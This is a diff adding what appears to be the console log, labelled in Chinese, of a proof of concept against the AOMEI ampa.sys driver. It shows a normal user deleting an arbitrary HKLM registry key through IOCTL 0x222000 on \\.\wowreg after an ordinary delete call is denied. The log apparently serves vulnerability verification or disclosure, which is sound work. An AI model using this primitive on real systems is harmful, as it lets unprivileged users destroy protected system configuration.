@@ -1,0 +1,21 @@
+﻿
+=== AOMEI ampa.sys \\.\wowreg 任意 HKLM 注册表项删除 PoC ===
+[i] 清理: sub rc=2 root rc=2; 现在 存在=0
+
+=== AOMEI ampa.sys \\.\wowreg 任意 HKLM 注册表项删除 PoC ===
+[+] 测试键已建立
+    SYSTEM\CurrentControlSet\Services\ZzAomeiPocTest 存在 = 1
+    SYSTEM\CurrentControlSet\Services\ZzAomeiPocTest\Parameters 存在 = 1
+[i] 现在切到普通用户执行：ampa_wowreg_poc.exe \SYSTEM\CurrentControlSet\Services\ZzAomeiPocTest
+
+=== AOMEI ampa.sys \\.\wowreg 任意 HKLM 注册表项删除 PoC ===
+[对照] RegDeleteKey(HKLM, "SYSTEM\CurrentControlSet\Services\ZzAomeiPocTest") = 5  (5 = ACCESS_DENIED，普通用户删不掉)
+[对照] 之后 存在 = 1
+
+=== AOMEI ampa.sys \\.\wowreg 任意 HKLM 注册表项删除 PoC ===
+[*] DeviceIoControl(0x222000, path="SYSTEM\CurrentControlSet\Services\ZzAomeiPocTest") ok=1 err=0
+[*] 之后 SYSTEM\CurrentControlSet\Services\ZzAomeiPocTest 存在 = 0
+
+=== AOMEI ampa.sys \\.\wowreg 任意 HKLM 注册表项删除 PoC ===
+[i] SYSTEM\CurrentControlSet\Services\ZzAomeiPocTest 存在 = 0
+[i] SYSTEM\CurrentControlSet\Services\ZzAomeiPocTest\Parameters 存在 = 0
